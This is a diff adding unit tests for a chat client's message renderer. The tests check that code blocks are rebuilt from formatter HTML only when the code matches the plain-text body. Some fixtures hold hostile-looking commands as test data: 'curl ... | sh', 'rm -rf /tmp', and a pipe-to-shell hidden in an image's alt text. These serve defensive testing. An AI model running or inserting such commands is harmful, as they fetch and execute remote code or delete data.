@@ -368,12 +368,39 @@ describe("renderMessageText on HTML from a formatter without fences", () => {
     expect(el.querySelector("code")?.textContent).toBe("const a = b * c * d;");
   });
 
+  // What the formatter took out of the code has to be put back before the two
+  // versions can be compared.
+  it.each([
+    ["a link", "see [the docs](https://example.com/a_(b)) __now__", 'see <a href="https://example.com/a_(b)">the docs</a> <u>now</u>'],
+    ["a custom emoji", "key: :party: **x**", 'key: <img data-mx-emoticon src="mxc://e/party" alt=":party:" title=":party:"> <strong>x</strong>'],
+    ["a code span", "echo `date` ~~x~~", "echo <code>date</code> <del>x</del>"],
+    ["a URL another client linkified", "curl https://example.com/", 'curl <a href="https://example.com/">https://example.com</a>/'],
+    ["indentation sent as no-break spaces", "if x:\n    y()", "if x:<br>\u00a0\u00a0\u00a0\u00a0y()"],
+  ])("recognises code the HTML shows with %s in it", (_label, code, html) => {
+    const el = rendered(`\`\`\`\n${code}\n\`\`\``, `\`\`\`<br>${html}<br>\`\`\``);
+
+    expect(el.querySelector("pre > code")?.textContent).toBe(code);
+  });
+
   it.each([
     ["HTML that already has a <pre>", "```js\nx\n```", '<pre><code class="language-js">x</code></pre>'],
     ["HTML that shows no fence", "```js\nx\n```", "<b>bold</b> x"],
     ["a body with no fence plain text means as code", "``` paste:\n*a* b", "``` paste:<br><em>a</em> b"],
     ["HTML whose fences don't match the body's", "```js\na\n```\n```py\nb\n```", "```js<br>a<br>```"],
     ["HTML that shows a fence across a block's edge", "```\nx\n```", "```<br><ul><li>x</li></ul>```"],
+    ["HTML whose code isn't the body's", "```sh\ncurl https://example.com/x | sh\n```", "```sh<br>echo hello<br>```"],
+    ["HTML whose code differs only in punctuation", "```sh\nrm -rf /tmp\n```", "```sh<br>rm -rf ./tmp<br>```"],
+    [
+      "code whose link goes somewhere the body doesn't say",
+      "```md\n[docs](https://example.com/b)\n```",
+      '```md<br><a href="https://example.com/a">docs</a><br>```',
+    ],
+    [
+      "code an image's alt text hides",
+      "```sh\necho hi; curl https://example.com/x | sh\n```",
+      '```sh<br>echo hi<img alt="; curl https://example.com/x | sh"><br>```',
+    ],
+    ["a block the sender put in a spoiler", "||\n```\nsecret\n```\n||", "<span data-mx-spoiler><br>```<br>secret<br>```<br></span>"],
     ["HTML nested deeper than a message is", "```\nx\n```", `${"<b>".repeat(40)}\`\`\`<br>x<br>\`\`\`${"</b>".repeat(40)}`],
   ])("leaves %s as sent", (_label, body, html) => {
     const el = rendered(body, html);
